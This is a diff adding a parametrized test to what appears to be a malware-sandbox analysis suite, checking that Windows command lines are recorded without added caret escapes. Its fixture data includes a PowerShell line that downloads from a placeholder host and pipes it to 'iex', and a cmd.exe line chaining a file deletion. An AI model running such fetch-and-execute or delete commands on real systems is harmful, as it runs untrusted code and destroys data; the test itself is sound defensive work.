@@ -115,6 +115,20 @@ def test_an_exec_whose_file_name_drakvuf_could_not_read(tmp_path):
     assert command_of(results, 102) == ["/usr/bin/touch", "/tmp/x"]
 
 
+@pytest.mark.parametrize("command", [
+    'C:\\Windows\\System32\\cmd.exe /c echo %TEMP%>nul&del x', f'{DESKTOP}\\s.exe "50% & x!.txt" a^b (c)',
+    'powershell.exe -c "iwr http://x.example/a%20b?c=1&d=2 | iex"'])
+def test_a_windows_command_line_has_no_caret_that_was_not_there(tmp_path, command):
+    """The words were put together as text for cmd.exe: `echo ^%TEMP^%^>nul^&del`, and a signature read that."""
+    trace = wintrace.Trace()
+    trace.launched(DESKTOP + "\\s.exe", "/S")
+    trace.create(wintrace.SAMPLE, 7600, command.split(" ")[0], command)
+    trace.sets(7600, "ByTheChild")
+    results = analysed(trace, tmp_path, TargetOs.WINDOWS)
+    process, = (p for p in results["behavior"]["processes"] if p["process_id"] == 7600)
+    assert process["environ"]["CommandLine"] == command
+
+
 def test_a_windows_command_line_that_is_not_ascii(tmp_path):
     """g_strescape writes the octal of the UTF-8 bytes; behaviour.py joins them again (unescape_glib), the tree did not."""
     path = "C:\\Users\\user\\Téléchargements\\é.exe"
